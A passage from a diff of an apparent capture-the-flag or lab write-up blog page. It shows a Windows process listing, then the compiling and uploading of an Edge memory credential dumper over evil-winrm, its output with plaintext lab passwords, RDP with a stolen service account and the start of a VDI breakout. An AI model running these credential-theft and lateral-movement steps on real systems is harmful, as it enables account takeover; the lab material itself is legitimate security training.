+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">632</span>      <span style="color:#ae81ff">11</span>     <span style="color:#ae81ff">4748</span>      <span style="color:#ae81ff">11568</span>               <span style="color:#ae81ff">716</span>   <span style="color:#ae81ff">0</span> services
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">373</span>      <span style="color:#ae81ff">19</span>     <span style="color:#ae81ff">6372</span>      <span style="color:#ae81ff">39296</span>       0.13   <span style="color:#ae81ff">3504</span>   <span style="color:#ae81ff">1</span> ShellHost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">510</span>      <span style="color:#ae81ff">17</span>     <span style="color:#ae81ff">6104</span>      <span style="color:#ae81ff">35896</span>       1.03   <span style="color:#ae81ff">4052</span>   <span style="color:#ae81ff">1</span> sihost
+</span></span><span style="display:flex;"><span>     <span style="color:#ae81ff">58</span>       <span style="color:#ae81ff">4</span>     <span style="color:#ae81ff">1128</span>       <span style="color:#ae81ff">1620</span>               <span style="color:#ae81ff">380</span>   <span style="color:#ae81ff">0</span> smss
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">453</span>      <span style="color:#ae81ff">22</span>     <span style="color:#ae81ff">5952</span>      <span style="color:#ae81ff">22288</span>              <span style="color:#ae81ff">2400</span>   <span style="color:#ae81ff">0</span> spoolsv
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">841</span>      <span style="color:#ae81ff">38</span>    <span style="color:#ae81ff">39404</span>     <span style="color:#ae81ff">108372</span>       1.36   <span style="color:#ae81ff">5724</span>   <span style="color:#ae81ff">1</span> StartMenuExperienceHost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">639</span>      <span style="color:#ae81ff">21</span>     <span style="color:#ae81ff">5092</span>      <span style="color:#ae81ff">18668</span>               <span style="color:#ae81ff">348</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">241</span>      <span style="color:#ae81ff">12</span>     <span style="color:#ae81ff">2512</span>      <span style="color:#ae81ff">12848</span>               <span style="color:#ae81ff">404</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">174</span>      <span style="color:#ae81ff">10</span>     <span style="color:#ae81ff">1816</span>       <span style="color:#ae81ff">9692</span>               <span style="color:#ae81ff">408</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">264</span>      <span style="color:#ae81ff">13</span>     <span style="color:#ae81ff">2752</span>      <span style="color:#ae81ff">15776</span>       0.05    <span style="color:#ae81ff">456</span>   <span style="color:#ae81ff">1</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">920</span>      <span style="color:#ae81ff">22</span>     <span style="color:#ae81ff">7084</span>      <span style="color:#ae81ff">31924</span>               <span style="color:#ae81ff">852</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>   <span style="color:#ae81ff">1002</span>      <span style="color:#ae81ff">18</span>     <span style="color:#ae81ff">5248</span>      <span style="color:#ae81ff">14904</span>               <span style="color:#ae81ff">968</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">316</span>      <span style="color:#ae81ff">13</span>     <span style="color:#ae81ff">2960</span>      <span style="color:#ae81ff">14688</span>              <span style="color:#ae81ff">1016</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">206</span>      <span style="color:#ae81ff">12</span>     <span style="color:#ae81ff">2316</span>      <span style="color:#ae81ff">12736</span>              <span style="color:#ae81ff">1032</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">163</span>       <span style="color:#ae81ff">9</span>     <span style="color:#ae81ff">1676</span>       <span style="color:#ae81ff">9012</span>              <span style="color:#ae81ff">1040</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">115</span>       <span style="color:#ae81ff">7</span>     <span style="color:#ae81ff">1264</span>       <span style="color:#ae81ff">7000</span>              <span style="color:#ae81ff">1096</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">253</span>      <span style="color:#ae81ff">10</span>     <span style="color:#ae81ff">1900</span>      <span style="color:#ae81ff">10684</span>              <span style="color:#ae81ff">1104</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">127</span>      <span style="color:#ae81ff">16</span>     <span style="color:#ae81ff">3276</span>       <span style="color:#ae81ff">9024</span>              <span style="color:#ae81ff">1120</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">718</span>      <span style="color:#ae81ff">18</span>     <span style="color:#ae81ff">4356</span>      <span style="color:#ae81ff">18388</span>              <span style="color:#ae81ff">1200</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">405</span>      <span style="color:#ae81ff">13</span>    <span style="color:#ae81ff">17740</span>      <span style="color:#ae81ff">24232</span>              <span style="color:#ae81ff">1336</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">207</span>      <span style="color:#ae81ff">11</span>     <span style="color:#ae81ff">2460</span>      <span style="color:#ae81ff">14736</span>              <span style="color:#ae81ff">1360</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">189</span>      <span style="color:#ae81ff">10</span>     <span style="color:#ae81ff">1864</span>       <span style="color:#ae81ff">9836</span>              <span style="color:#ae81ff">1368</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">172</span>      <span style="color:#ae81ff">10</span>     <span style="color:#ae81ff">2060</span>      <span style="color:#ae81ff">10512</span>              <span style="color:#ae81ff">1380</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">153</span>       <span style="color:#ae81ff">8</span>     <span style="color:#ae81ff">1372</span>       <span style="color:#ae81ff">7512</span>              <span style="color:#ae81ff">1400</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">179</span>       <span style="color:#ae81ff">9</span>     <span style="color:#ae81ff">1600</span>       <span style="color:#ae81ff">8796</span>              <span style="color:#ae81ff">1432</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">171</span>      <span style="color:#ae81ff">10</span>     <span style="color:#ae81ff">1784</span>      <span style="color:#ae81ff">10592</span>              <span style="color:#ae81ff">1476</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">147</span>       <span style="color:#ae81ff">9</span>     <span style="color:#ae81ff">1552</span>       <span style="color:#ae81ff">9572</span>              <span style="color:#ae81ff">1504</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">167</span>      <span style="color:#ae81ff">10</span>     <span style="color:#ae81ff">1844</span>       <span style="color:#ae81ff">9540</span>              <span style="color:#ae81ff">1512</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">268</span>      <span style="color:#ae81ff">15</span>     <span style="color:#ae81ff">2740</span>      <span style="color:#ae81ff">10964</span>              <span style="color:#ae81ff">1616</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">345</span>      <span style="color:#ae81ff">16</span>     <span style="color:#ae81ff">5376</span>      <span style="color:#ae81ff">15724</span>              <span style="color:#ae81ff">1676</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">198</span>      <span style="color:#ae81ff">10</span>     <span style="color:#ae81ff">1872</span>      <span style="color:#ae81ff">11292</span>              <span style="color:#ae81ff">1712</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">162</span>       <span style="color:#ae81ff">9</span>     <span style="color:#ae81ff">1532</span>       <span style="color:#ae81ff">9108</span>              <span style="color:#ae81ff">1800</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">130</span>       <span style="color:#ae81ff">8</span>     <span style="color:#ae81ff">1340</span>       <span style="color:#ae81ff">8240</span>              <span style="color:#ae81ff">1812</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">238</span>      <span style="color:#ae81ff">11</span>     <span style="color:#ae81ff">2340</span>      <span style="color:#ae81ff">10344</span>              <span style="color:#ae81ff">1820</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">345</span>      <span style="color:#ae81ff">11</span>     <span style="color:#ae81ff">2044</span>      <span style="color:#ae81ff">11584</span>              <span style="color:#ae81ff">2124</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">308</span>      <span style="color:#ae81ff">18</span>     <span style="color:#ae81ff">4652</span>      <span style="color:#ae81ff">30012</span>              <span style="color:#ae81ff">2132</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">190</span>      <span style="color:#ae81ff">12</span>     <span style="color:#ae81ff">1964</span>      <span style="color:#ae81ff">15624</span>              <span style="color:#ae81ff">2200</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">145</span>       <span style="color:#ae81ff">7</span>     <span style="color:#ae81ff">1544</span>       <span style="color:#ae81ff">7964</span>              <span style="color:#ae81ff">2340</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">218</span>      <span style="color:#ae81ff">10</span>     <span style="color:#ae81ff">2292</span>      <span style="color:#ae81ff">12580</span>              <span style="color:#ae81ff">2348</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">421</span>      <span style="color:#ae81ff">31</span>     <span style="color:#ae81ff">8644</span>      <span style="color:#ae81ff">22596</span>              <span style="color:#ae81ff">2468</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">179</span>      <span style="color:#ae81ff">10</span>     <span style="color:#ae81ff">1824</span>      <span style="color:#ae81ff">10008</span>              <span style="color:#ae81ff">2512</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">240</span>      <span style="color:#ae81ff">14</span>     <span style="color:#ae81ff">2196</span>      <span style="color:#ae81ff">12080</span>              <span style="color:#ae81ff">2572</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">398</span>      <span style="color:#ae81ff">15</span>     <span style="color:#ae81ff">6980</span>      <span style="color:#ae81ff">20648</span>              <span style="color:#ae81ff">2720</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">196</span>      <span style="color:#ae81ff">23</span>     <span style="color:#ae81ff">2788</span>      <span style="color:#ae81ff">13592</span>              <span style="color:#ae81ff">2728</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">575</span>      <span style="color:#ae81ff">23</span>    <span style="color:#ae81ff">17572</span>      <span style="color:#ae81ff">50588</span>              <span style="color:#ae81ff">2736</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">122</span>       <span style="color:#ae81ff">8</span>     <span style="color:#ae81ff">1488</span>       <span style="color:#ae81ff">9116</span>              <span style="color:#ae81ff">2756</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">377</span>      <span style="color:#ae81ff">15</span>     <span style="color:#ae81ff">2744</span>      <span style="color:#ae81ff">14032</span>              <span style="color:#ae81ff">2776</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">139</span>       <span style="color:#ae81ff">9</span>     <span style="color:#ae81ff">1576</span>       <span style="color:#ae81ff">8496</span>              <span style="color:#ae81ff">2872</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">263</span>      <span style="color:#ae81ff">13</span>     <span style="color:#ae81ff">2988</span>      <span style="color:#ae81ff">16676</span>              <span style="color:#ae81ff">2880</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">298</span>       <span style="color:#ae81ff">9</span>     <span style="color:#ae81ff">7424</span>      <span style="color:#ae81ff">18648</span>              <span style="color:#ae81ff">2888</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">130</span>       <span style="color:#ae81ff">7</span>     <span style="color:#ae81ff">1268</span>       <span style="color:#ae81ff">7240</span>              <span style="color:#ae81ff">2932</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">206</span>      <span style="color:#ae81ff">11</span>     <span style="color:#ae81ff">2212</span>      <span style="color:#ae81ff">11012</span>              <span style="color:#ae81ff">2956</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">211</span>      <span style="color:#ae81ff">13</span>     <span style="color:#ae81ff">1844</span>       <span style="color:#ae81ff">9968</span>              <span style="color:#ae81ff">2980</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">267</span>      <span style="color:#ae81ff">26</span>     <span style="color:#ae81ff">3056</span>      <span style="color:#ae81ff">16148</span>              <span style="color:#ae81ff">3000</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">237</span>      <span style="color:#ae81ff">11</span>     <span style="color:#ae81ff">2828</span>      <span style="color:#ae81ff">20376</span>              <span style="color:#ae81ff">3012</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">158</span>      <span style="color:#ae81ff">10</span>     <span style="color:#ae81ff">1764</span>       <span style="color:#ae81ff">9400</span>              <span style="color:#ae81ff">3916</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">191</span>      <span style="color:#ae81ff">15</span>     <span style="color:#ae81ff">6388</span>      <span style="color:#ae81ff">13416</span>              <span style="color:#ae81ff">4000</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">202</span>      <span style="color:#ae81ff">11</span>     <span style="color:#ae81ff">2900</span>      <span style="color:#ae81ff">12632</span>              <span style="color:#ae81ff">4024</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">327</span>      <span style="color:#ae81ff">15</span>     <span style="color:#ae81ff">4224</span>      <span style="color:#ae81ff">21600</span>       0.19   <span style="color:#ae81ff">4148</span>   <span style="color:#ae81ff">1</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">343</span>      <span style="color:#ae81ff">16</span>     <span style="color:#ae81ff">5452</span>      <span style="color:#ae81ff">31108</span>       0.34   <span style="color:#ae81ff">4164</span>   <span style="color:#ae81ff">1</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">131</span>       <span style="color:#ae81ff">9</span>     <span style="color:#ae81ff">1660</span>       <span style="color:#ae81ff">9588</span>              <span style="color:#ae81ff">4172</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">254</span>      <span style="color:#ae81ff">16</span>     <span style="color:#ae81ff">4040</span>      <span style="color:#ae81ff">17772</span>              <span style="color:#ae81ff">4180</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">137</span>       <span style="color:#ae81ff">8</span>     <span style="color:#ae81ff">1724</span>       <span style="color:#ae81ff">8764</span>              <span style="color:#ae81ff">4184</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">259</span>      <span style="color:#ae81ff">14</span>     <span style="color:#ae81ff">3396</span>      <span style="color:#ae81ff">16464</span>              <span style="color:#ae81ff">4408</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">181</span>      <span style="color:#ae81ff">10</span>     <span style="color:#ae81ff">2784</span>      <span style="color:#ae81ff">18216</span>       0.05   <span style="color:#ae81ff">4496</span>   <span style="color:#ae81ff">1</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">258</span>      <span style="color:#ae81ff">14</span>     <span style="color:#ae81ff">3460</span>      <span style="color:#ae81ff">24280</span>              <span style="color:#ae81ff">4548</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">266</span>      <span style="color:#ae81ff">14</span>     <span style="color:#ae81ff">3240</span>      <span style="color:#ae81ff">18600</span>              <span style="color:#ae81ff">4780</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">264</span>      <span style="color:#ae81ff">20</span>     <span style="color:#ae81ff">7816</span>      <span style="color:#ae81ff">17336</span>              <span style="color:#ae81ff">4912</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">296</span>      <span style="color:#ae81ff">15</span>     <span style="color:#ae81ff">8148</span>      <span style="color:#ae81ff">14036</span>              <span style="color:#ae81ff">4920</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">161</span>      <span style="color:#ae81ff">10</span>     <span style="color:#ae81ff">1892</span>       <span style="color:#ae81ff">9920</span>              <span style="color:#ae81ff">5064</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">137</span>       <span style="color:#ae81ff">9</span>     <span style="color:#ae81ff">1716</span>       <span style="color:#ae81ff">8456</span>              <span style="color:#ae81ff">5104</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">159</span>      <span style="color:#ae81ff">10</span>     <span style="color:#ae81ff">1632</span>      <span style="color:#ae81ff">11236</span>              <span style="color:#ae81ff">5436</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">186</span>      <span style="color:#ae81ff">10</span>     <span style="color:#ae81ff">2408</span>      <span style="color:#ae81ff">13420</span>              <span style="color:#ae81ff">5928</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">132</span>       <span style="color:#ae81ff">8</span>     <span style="color:#ae81ff">1476</span>      <span style="color:#ae81ff">10104</span>       0.05   <span style="color:#ae81ff">6008</span>   <span style="color:#ae81ff">1</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">285</span>      <span style="color:#ae81ff">14</span>     <span style="color:#ae81ff">3716</span>      <span style="color:#ae81ff">19912</span>              <span style="color:#ae81ff">6168</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">233</span>      <span style="color:#ae81ff">13</span>     <span style="color:#ae81ff">3000</span>      <span style="color:#ae81ff">20320</span>              <span style="color:#ae81ff">6636</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">496</span>      <span style="color:#ae81ff">30</span>    <span style="color:#ae81ff">10064</span>      <span style="color:#ae81ff">27664</span>              <span style="color:#ae81ff">6740</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">287</span>      <span style="color:#ae81ff">12</span>     <span style="color:#ae81ff">2620</span>      <span style="color:#ae81ff">15464</span>              <span style="color:#ae81ff">7408</span>   <span style="color:#ae81ff">0</span> svchost
+</span></span><span style="display:flex;"><span>   <span style="color:#ae81ff">2169</span>       <span style="color:#ae81ff">0</span>       <span style="color:#ae81ff">44</span>        <span style="color:#ae81ff">156</span>                 <span style="color:#ae81ff">4</span>   <span style="color:#ae81ff">0</span> System
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">356</span>      <span style="color:#ae81ff">21</span>    <span style="color:#ae81ff">14596</span>      <span style="color:#ae81ff">25624</span>              <span style="color:#ae81ff">1160</span>   <span style="color:#ae81ff">0</span> taskhostw
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">223</span>      <span style="color:#ae81ff">22</span>     <span style="color:#ae81ff">4168</span>      <span style="color:#ae81ff">16216</span>       0.11   <span style="color:#ae81ff">4356</span>   <span style="color:#ae81ff">1</span> taskhostw
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">290</span>      <span style="color:#ae81ff">16</span>   <span style="color:#ae81ff">224556</span>     <span style="color:#ae81ff">187908</span>               <span style="color:#ae81ff">308</span>   <span style="color:#ae81ff">0</span> TiWorker
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">146</span>      <span style="color:#ae81ff">10</span>     <span style="color:#ae81ff">1888</span>       <span style="color:#ae81ff">9728</span>              <span style="color:#ae81ff">6776</span>   <span style="color:#ae81ff">0</span> TrustedInstaller
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">198</span>      <span style="color:#ae81ff">12</span>    <span style="color:#ae81ff">11900</span>      <span style="color:#ae81ff">13352</span>              <span style="color:#ae81ff">3024</span>   <span style="color:#ae81ff">0</span> VantaraMonitor
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">162</span>      <span style="color:#ae81ff">11</span>     <span style="color:#ae81ff">1516</span>       <span style="color:#ae81ff">9476</span>               <span style="color:#ae81ff">632</span>   <span style="color:#ae81ff">0</span> wininit
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">294</span>      <span style="color:#ae81ff">14</span>     <span style="color:#ae81ff">2928</span>      <span style="color:#ae81ff">16508</span>               <span style="color:#ae81ff">648</span>   <span style="color:#ae81ff">1</span> winlogon
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">178</span>      <span style="color:#ae81ff">11</span>     <span style="color:#ae81ff">2556</span>      <span style="color:#ae81ff">12352</span>              <span style="color:#ae81ff">8056</span>   <span style="color:#ae81ff">0</span> WmiPrvSE
+</span></span><span style="display:flex;"><span>   <span style="color:#ae81ff">1015</span>      <span style="color:#ae81ff">29</span>    <span style="color:#ae81ff">64056</span>      <span style="color:#ae81ff">89388</span>       1.42   <span style="color:#ae81ff">3728</span>   <span style="color:#ae81ff">0</span> wsmprovhost
+</span></span></code></pre></div><p>and its running good.<br>
+what the security flaw is edge does:<br>
+<img src="/blog/images/blog-ul-meu/static/Pasted%20image%2020261207111215.png" alt="">
+</p>
+<p>ok knowing that we can search online for a tool that dumps the password form edge memory.<br>
+and we found edgesnaper :https://github.com/Dragkob/EdgeSnapper<br>
+follow the commands bellow:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>// some may need to install this first 
+</span></span><span style="display:flex;"><span>sudo apt install g++-mingw-w64-x86-64
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>// we will use the beta path , in the readme they are swapped 
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~/Downloads/edge/EdgeSnapper/PathBeta<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─ x86_64-w64-mingw32-g++ edgeSnapper.cpp -o edgeSnapper.exe -static -static-libgcc -static-libstdc++ -ldbghelp -lpsapi
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~/Downloads/edge/EdgeSnapper/PathBeta<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─ pwd
+</span></span><span style="display:flex;"><span>/home/k/Downloads/edge/EdgeSnapper/PathBeta
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~/Downloads/edge/EdgeSnapper/PathBeta<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─ ls
+</span></span><span style="display:flex;"><span>edgeSnapper.cpp  edgeSnapper.exe
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~/Downloads/edge/EdgeSnapper/PathBeta<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─
+</span></span></code></pre></div><p>after we compile and got a .exe , go into the already running instance of <code>evil-winrm</code> and upload the .exe  , run : <code>upload &lt;YOUR_FULL_PATH_TO_THE_.EXE&gt;</code> on the instance<br>
+after that we can run it , and we got some new creds:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>*Evil-WinRM* PS C:\Users\jmorris.EC2AMAZ-RF8VAN5\Desktop&gt; ./edgeSnapper.exe
+</span></span><span style="display:flex;"><span>[*] Scanning processes <span style="color:#66d9ef">for</span> msedge.exe
+</span></span><span style="display:flex;"><span>[+] Found msedge.exe at PID <span style="color:#ae81ff">7112</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>[*] Creating handle to <span style="color:#66d9ef">process</span> <span style="color:#ae81ff">7112</span>
+</span></span><span style="display:flex;"><span>[+] Handle to <span style="color:#66d9ef">process</span> acquired!
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>[*] Attempting <span style="color:#66d9ef">Process</span> Snapshot...
+</span></span><span style="display:flex;"><span>[+] <span style="color:#66d9ef">Process</span> successfully Snapshotted!
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>[*] Scanning frozen snapshot regions...
+</span></span><span style="display:flex;"><span>------------------------------------------
+</span></span><span style="display:flex;"><span>Username/eMail<span style="color:#960050;background-color:#1e0010">:</span> jmorris
+</span></span><span style="display:flex;"><span>Password<span style="color:#960050;background-color:#1e0010">:</span>       JFH823*&amp;%^&amp;21jdsf823&amp;$*sjksa812723
+</span></span><span style="display:flex;"><span>------------------------------------------
+</span></span><span style="display:flex;"><span>Username/eMail<span style="color:#960050;background-color:#1e0010">:</span> svc_vdi
+</span></span><span style="display:flex;"><span>Password<span style="color:#960050;background-color:#1e0010">:</span>       V@ntara<span style="color:#75715e">#Ops1</span>
+</span></span><span style="display:flex;"><span>------------------------------------------
+</span></span><span style="display:flex;"><span>Username/eMail<span style="color:#960050;background-color:#1e0010">:</span> jmorris
+</span></span><span style="display:flex;"><span>Password<span style="color:#960050;background-color:#1e0010">:</span>       Fabricat!on2025
+</span></span><span style="display:flex;"><span>------------------------------------------
+</span></span><span style="display:flex;"><span>Username/eMail<span style="color:#960050;background-color:#1e0010">:</span> sburns
+</span></span><span style="display:flex;"><span>Password<span style="color:#960050;background-color:#1e0010">:</span>       <span style="color:#ae81ff">875</span>&amp;%(<span style="color:#75715e">#@hjdJFU823kFKh8234</span>
+</span></span><span style="display:flex;"><span>------------------------------------------
+</span></span><span style="display:flex;"><span>Username/eMail<span style="color:#960050;background-color:#1e0010">:</span> jmorris
+</span></span><span style="display:flex;"><span>Password<span style="color:#960050;background-color:#1e0010">:</span>       1qazxsw2!QAZXSW@
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>[*] Task complete.
+</span></span><span style="display:flex;"><span>*Evil-WinRM* PS C:\Users\jmorris.EC2AMAZ-RF8VAN5\Desktop&gt;
+</span></span></code></pre></div><p>cool.<br>
+now we will use remmina to rdp to some of this new accounts , because they don&rsquo;t have configured the evil-winrm on them<br>
+use the svc_vdi one<br>
+<img src="/blog/images/blog-ul-meu/static/Pasted%20image%2020261207115006.png" alt="">
+<br>
+on this page use the same creds again<br>
+<img src="/blog/images/blog-ul-meu/static/Pasted%20image%2020261207115031.png" alt="">
+<br>
+exploring the dashboard we found this link<br>
+<img src="/blog/images/blog-ul-meu/static/Pasted%20image%2020261207115214.png" alt="">
+</p>
+<blockquote>
+<p>click a few times on it , it will reset the login procces beacuse dvi are buggy , after 3 or 4 times it should open a webpage that looks like this<br>
+<img src="/blog/images/blog-ul-meu/static/Pasted%20image%2020261207115138.png" alt="">
+</p>
+</blockquote>
+<p>inside the url bar insert this<br>
+<code>C:\windows\system32\cmd.exe</code><br>
+a cmd.exe will start to download.<br>
